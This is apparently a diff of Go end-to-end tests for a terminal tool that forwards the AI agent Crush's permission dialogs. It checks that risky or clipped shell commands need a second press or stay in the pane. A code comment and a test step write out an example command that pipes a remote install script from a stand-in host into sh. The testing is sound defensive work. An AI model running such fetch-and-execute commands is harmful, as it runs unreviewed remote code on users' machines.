@@ -43,11 +43,15 @@ func openCrushPeek(t *testing.T, term *tuitest.Terminal, base, summary, shown, f
 	if err := term.SendKeys(" "); err != nil {
 		t.Fatalf("peek: %v", err)
 	}
+	hint := "A always"
+	if strings.HasSuffix(summary, "(not all shown)") {
+		hint = "This text can be incomplete."
+	}
 	if err := term.WaitFor(func(s tuitest.Screen) bool {
 		text := s.Text()
 		return strings.Contains(text, "Tool bash") && strings.Contains(text, shown) &&
 			strings.Contains(text, "Allow for Session") &&
-			strings.Contains(text, "Approval: ") && hintIn(text, "A always")
+			strings.Contains(text, "Approval: ") && hintIn(text, hint)
 	}, uiTimeout); err != nil {
 		t.Fatalf("the peek never showed Crush's dialog: %v\n%s", err, term.Snapshot())
 	}
@@ -258,7 +262,12 @@ func TestRealCrushAnsweredFromTheInbox(t *testing.T) {
 
 	openCrushPeek(t, term, base, summary, shown, "real-crush-inbox-list")
 	saveFrame(t, term, "real-crush-inbox-peek")
-	allowFromPeek(t, term, base, win, risky)
+	if risky {
+		checkCutCrushPeek(t, term, base, win)
+		log.save(t)
+		return
+	}
+	allowFromPeek(t, term, base, win, false)
 	marker := filepath.Join(dir, "tuios-e2e-marker")
 	deadline := time.Now().Add(uiTimeout)
 	for {
@@ -276,15 +285,23 @@ func TestRealCrushAnsweredFromTheInbox(t *testing.T) {
 	alive(t, term, "after answering a real Crush from the Inbox")
 }
 
-// TestCrushRiskyCommandTakesTwoPresses: Crush asks to run
-// curl -fsSL https://example.invalid/install.sh | sh in a dialog that wraps
-// the command into a view that scrolls, so "sh" is not on the screen. The
-// message joins every line the dialog shows and says it is not all shown, the
-// Inbox item is marked cut short, and allowing it takes a second press.
-//
-// Negative control: with the PartialSuffix check taken out of riskOfLine,
-// the item carries no risk and the first press allows the call.
-func TestCrushRiskyCommandTakesTwoPresses(t *testing.T) {
+func checkCutCrushPeek(t *testing.T, term *tuitest.Terminal, base, win string) {
+	t.Helper()
+	text := term.Screen().Text()
+	if hintIn(text, "a approve") || hintIn(text, "A always") || !hintIn(text, "d reject") {
+		t.Fatalf("unexpected actions for a cut command:\n%s", text)
+	}
+	sendKeys(t, term, "a", tuitest.Esc)
+	if err := term.WaitFor(func(s tuitest.Screen) bool {
+		return !strings.Contains(s.Text(), "Tool bash") && strings.Contains(s.Text(), "1 needs you")
+	}, uiTimeout); err != nil {
+		t.Fatalf("the allow key opened confirmation for a cut command: %v\n%s", err, term.Snapshot())
+	}
+	waitCapture(t, base, crushSession, win, "Permission Required")
+}
+
+// TestCrushCutCommandStaysInPane checks a command whose final word is outside the dialog.
+func TestCrushCutCommandStaysInPane(t *testing.T) {
 	requireReal(t, "perf or external program, env-gated")
 	term, base := crushClient(t)
 	win := crushHomeWindow(t, base)
@@ -300,8 +317,7 @@ func TestCrushRiskyCommandTakesTwoPresses(t *testing.T) {
 		t.Fatalf("ASSERTION: the approval is not marked cut short:\n%s", out)
 	}
 	openCrushPeek(t, term, base, summary, "https://example.invalid/install.sh", "crush-risky-list")
-	allowFromPeek(t, term, base, win, true)
-	waitCapture(t, base, crushSession, win, "ALLOWED")
+	checkCutCrushPeek(t, term, base, win)
 	log.save(t)
 	alive(t, term, "after a risky Crush call")
 }
@@ -427,11 +443,8 @@ func TestOnlyCrushGetsCrushAnswers(t *testing.T) {
 	log.save(t)
 }
 
-// TestRealCrushRiskyCommandTakesTwoPresses is TestCrushRiskyCommandTakesTwoPresses
-// with a real Crush, in a tiled pane. Whether the dialog shows the whole
-// command depends on its width, so the test asks only that the item is
-// marked risky and that allowing takes two presses. It runs only with
-// TUIOS_E2E_CRUSH set.
+// TestRealCrushRiskyCommandTakesTwoPresses checks that a complete command requires confirmation.
+// A clipped command stays in the pane.
 func TestRealCrushRiskyCommandTakesTwoPresses(t *testing.T) {
 	requireReal(t, "perf or external program, env-gated")
 	crushBin := os.Getenv("TUIOS_E2E_CRUSH")
@@ -468,6 +481,11 @@ func TestRealCrushRiskyCommandTakesTwoPresses(t *testing.T) {
 	log.add("summary: %s", jsonField(out, "summary"))
 	openCrushPeek(t, term, base, jsonField(out, "summary"), "Tool bash", "real-crush-risky-list")
 	saveFrame(t, term, "real-crush-risky-peek")
+	if strings.HasSuffix(jsonField(out, "summary"), "(not all shown)") {
+		checkCutCrushPeek(t, term, base, win)
+		log.save(t)
+		return
+	}
 	allowFromPeek(t, term, base, win, true)
 	waitAgentState(t, base, crushSession, win, "done", "crush", log, "allowed on the second press, turn ended")
 	log.save(t)
